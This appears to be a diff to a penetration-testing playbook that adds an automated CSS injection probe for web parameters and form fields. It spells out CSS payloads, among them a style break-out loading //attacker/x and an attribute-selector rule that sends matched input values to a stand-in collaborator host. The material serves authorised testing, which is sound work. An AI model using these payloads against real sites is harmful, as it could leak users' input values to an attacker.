@@ -18,13 +18,22 @@ steps:
     command: >-
       grep -rhnoiE 'style\s*=|<style|cssText|\.style\.' {ev:site-assets}/site {ev:http-root-https}/body.html 2>/dev/null | head -30
       || echo "no obvious style sink; confirm reflected inputs by hand"
-  - summary: Inject CSS and test exfiltration (manual)
+  - summary: Inject CSS and test exfiltration (Tools button + manual PoC)
     evidence: [css-injection-tests]
     operation: >-
-      Into inputs reflected into a style attribute or <style> inject a closing brace plus a
-      rule (`}body{background:url(//attacker/x)}`) and an attribute selector that triggers a
-      background request for a matched value, and check whether the CSS applies and a value
-      can be exfiltrated. Keep a PoC in css-injection-tests.
+      Automated by agreement (mutating): Tools > CSS injection probe (`wstg-cssi`). For each
+      GET parameter and each POST form field found in the crawl/HAR it sends a style-attribute
+      break-out (`red;background:url(//cssmark.test/MARK)`), a style-block rule
+      (`}#MARKx{...}`), and an attribute-selector exfil rule, and reports per input injected
+      (the CSS came back un-encoded inside a `style="..."` attribute or a `<style>` block - CSS
+      injection works), escaped (it reached a style context but the CSS characters were
+      neutralised), not-in-style (reflected but outside any style context - that is HTML
+      injection, WSTG-CLNT-03), or not-reflected. It reuses the captured session and contacts
+      only the base host; the marker host is a non-resolving name and is never fetched.
+      STILL MANUAL: real value exfiltration is out-of-band - for an injected input, confirm the
+      display tampering in the browser and build the attribute-selector PoC
+      (`input[value^="a"]{background:url(//COLLABORATOR/a)}`) against a collaborator host you
+      control, watching for the background request. Keep the PoC in css-injection-tests.
   - summary: Judge CSS injection
     evidence: [css-injection-tests]
     ai_task: >-
